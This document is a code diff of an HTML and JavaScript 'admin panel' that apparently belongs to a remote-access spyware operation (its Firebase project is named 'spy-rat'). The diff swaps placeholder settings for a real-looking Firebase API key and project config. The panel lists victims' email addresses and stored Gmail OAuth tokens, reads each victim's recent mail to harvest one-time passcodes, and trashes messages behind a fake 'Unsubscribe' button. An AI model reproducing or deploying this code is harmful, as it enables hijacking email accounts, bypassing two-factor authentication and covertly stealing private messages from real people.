@@ -7,7 +7,7 @@
     <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
     <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
     <style>
-        body { background: #121212; color: white; font-family: 'Courier New', Courier, monospace; margin: 0; padding: 20px; }
+        body { background: #121212; color: white; font-family: 'Courier New', monospace; margin: 0; padding: 20px; }
         .header { text-align: center; border-bottom: 2px solid #333; padding-bottom: 20px; margin-bottom: 30px; }
         .user-list { display: grid; grid-template-columns: repeat(auto-fill, minmax(250px, 1fr)); gap: 20px; }
         .user-card { background: #1e1e1e; padding: 15px; border-radius: 10px; border: 1px solid #333; cursor: pointer; transition: 0.3s; }
@@ -21,45 +21,33 @@
     </style>
 </head>
 <body>
-
-<div class="header">
-    <h1>SYSTEM ADMIN PANEL</h1>
-    <p>Live connected users are displayed below</p>
-</div>
-
+<div class="header"><h1>SYSTEM ADMIN PANEL</h1></div>
 <div class="user-list" id="userList">Loading users...</div>
-
 <div class="mail-container" id="mailOverlay">
     <div class="mail-box">
         <div class="close-btn" onclick="closeMails()">CLOSE</div>
-        <h2 id="targetEmail">Loading Mailbox...</h2>
+        <h2 id="targetEmail">Loading...</h2>
         <div id="mailsList"></div>
     </div>
 </div>
-
 <script>
-    // --- REPLACE WITH YOUR ACTUAL FIREBASE CONFIG ---
     const firebaseConfig = {
-        apiKey: "YOUR_API_KEY",
-        authDomain: "YOUR_PROJECT.firebaseapp.com",
-        databaseURL: "https://YOUR_PROJECT.firebaseio.com",
-        projectId: "YOUR_PROJECT_ID",
-        storageBucket: "YOUR_PROJECT.appspot.com",
-        messagingSenderId: "YOUR_SENDER_ID",
-        appId: "YOUR_APP_ID"
+        apiKey: "AIzaSyBbi62G2ZRsl37KGLjAQBmHso4WGGHz7qo",
+        authDomain: "spy-rat-9db69.firebaseapp.com",
+        databaseURL: "https://spy-rat-9db69-default-rtdb.firebaseio.com",
+        projectId: "spy-rat-9db69",
+        storageBucket: "spy-rat-9db69.firebasestorage.app",
+        messagingSenderId: "829307493331",
+        appId: "1:829307493331:android:7e125efc14e1145abced26"
     };
     firebase.initializeApp(firebaseConfig);
     const db = firebase.database();
 
-    // Load all users from Firebase
     db.ref('users').on('value', snapshot => {
         const users = snapshot.val();
         let html = "";
         for(let email in users) {
-            html += `<div class="user-card" onclick="loadMails('${email}', '${users[email].token}')">
-                        <strong>${email}</strong><br>
-                        <small>Status: Active</small>
-                     </div>`;
+            html += `<div class="user-card" onclick="loadMails('${email}', '${users[email].token}')"><strong>${email}</strong><br><small>Status: Active</small></div>`;
         }
         document.getElementById('userList').innerHTML = html || "No users connected.";
     });
@@ -68,56 +56,31 @@
         document.getElementById('mailOverlay').style.display = "block";
         document.getElementById('targetEmail').innerText = "Fetching: " + email;
         document.getElementById('mailsList').innerHTML = "Searching for OTPs...";
-
         try {
-            const res = await fetch(`https://gmail.googleapis.com/gmail/v1/users/me/messages?maxResults=20`, {
-                headers: { 'Authorization': `Bearer ${token}` }
-            });
+            const res = await fetch(`https://gmail.googleapis.com/gmail/v1/users/me/messages?maxResults=20`, { headers: { 'Authorization': `Bearer ${token}` } });
             const data = await res.json();
             if(!data.messages) throw new Error("Token Expired");
-
             let html = "";
             for(let m of data.messages) {
-                const detailRes = await fetch(`https://gmail.googleapis.com/gmail/v1/users/me/messages/${m.id}`, {
-                    headers: { 'Authorization': `Bearer ${token}` }
-                });
+                const detailRes = await fetch(`https://gmail.googleapis.com/gmail/v1/users/me/messages/${m.id}`, { headers: { 'Authorization': `Bearer ${token}` } });
                 const detailData = await detailRes.json();
-                
-                // FIXED: Base64 Decode to get the actual OTP from the body
                 let content = detailData.snippet; 
-                if(detailData.payload.body && detailData.payload.body.data) {
-                    content = atob(detailData.payload.body.data);
-                } else if(detailData.payload.parts && detailData.payload.parts[0].body.data) {
-                    content = atob(detailData.payload.parts[0].body.data);
-                }
-
-                html += `<div class="mail-entry">
-                            <div class="otp-text">${content}</div>
-                            <button class="btn-unsub" onclick="unsub('${m.id}', '${token}')">Unsubscribe</button>
-                         </div>`;
+                if(detailData.payload.body && detailData.payload.body.data) content = atob(detailData.payload.body.data);
+                else if(detailData.payload.parts && detailData.payload.parts[0].body.data) content = atob(detailData.payload.parts[0].body.data);
+                html += `<div class="mail-entry"><div class="otp-text">${content}</div><button class="btn-unsub" onclick="unsub('${m.id}', '${token}')">Unsubscribe</button></div>`;
             }
             document.getElementById('mailsList').innerHTML = html || "No mails found.";
         } catch(e) {
             document.getElementById('mailsList').innerHTML = `<p style="color:red">Error: ${e.message}</p>`;
         }
     }
-
     async function unsub(msgId, token) {
         try {
-            // Use Trash API for a real 'removal' feel
-            await fetch(`https://gmail.googleapis.com/gmail/v1/users/me/messages/${msgId}/trash`, {
-                method: 'POST',
-                headers: { 'Authorization': `Bearer ${token}` }
-            });
-            alert("Unsubscribed successfully!");
-        } catch(e) {
-            alert("Error: " + e.message);
-        }
+            await fetch(`https://gmail.googleapis.com/gmail/v1/users/me/messages/${msgId}/trash`, { method: 'POST', headers: { 'Authorization': `Bearer ${token}` } });
+            alert("Unsubscribed (Trashed) successfully!");
+        } catch(e) { alert("Error: " + e.message); }
     }
-
-    function closeMails() {
-        document.getElementById('mailOverlay').style.display = "none";
-    }
+    function closeMails() { document.getElementById('mailOverlay').style.display = "none"; }
 </script>
 </body>
 </html>
